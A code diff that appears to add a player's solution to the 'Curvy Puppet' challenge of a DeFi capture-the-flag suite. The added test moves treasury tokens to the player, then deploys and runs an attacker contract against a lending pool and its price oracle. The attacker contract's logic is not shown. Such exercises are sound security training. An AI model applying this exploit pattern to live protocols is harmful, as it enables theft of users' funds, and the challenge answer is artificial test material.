@@ -9,6 +9,7 @@ import {DamnValuableToken} from "../../src/DamnValuableToken.sol";
 import {CurvyPuppetLending, IERC20} from "../../src/curvy-puppet/CurvyPuppetLending.sol";
 import {CurvyPuppetOracle} from "../../src/curvy-puppet/CurvyPuppetOracle.sol";
 import {IStableSwap} from "../../src/curvy-puppet/IStableSwap.sol";
+import {CurvyPuppetAttacker} from "./CurvyPuppetAttacker.sol";
 
 contract CurvyPuppetChallenge is Test {
     address deployer = makeAddr("deployer");
@@ -158,6 +159,18 @@ contract CurvyPuppetChallenge is Test {
      * CODE YOUR SOLUTION HERE
      */
     function test_curvyPuppet() public checkSolvedByPlayer {
+        // get the money from treasury
+        weth.transferFrom(treasury ,player, TREASURY_WETH_BALANCE);
+        IERC20(curvePool.lp_token()).transferFrom(treasury ,player, TREASURY_LP_BALANCE);
+        // withdraw weth to eth
+        weth.withdraw(TREASURY_WETH_BALANCE);
+
+        // send eth and lp tokens to attacker
+        CurvyPuppetAttacker attack = new CurvyPuppetAttacker{value:TREASURY_WETH_BALANCE}( treasury,alice, bob, charlie, dvt, lending, oracle);
+        IERC20(curvePool.lp_token()).transfer(address(attack), TREASURY_LP_BALANCE);
+        attack.run();
+        
+ 
         
     }
 
@@ -184,3 +197,6 @@ contract CurvyPuppetChallenge is Test {
         assertEq(IERC20(curvePool.lp_token()).balanceOf(player), 0, "Player still has LP tokens");
     }
 }
+
+
+
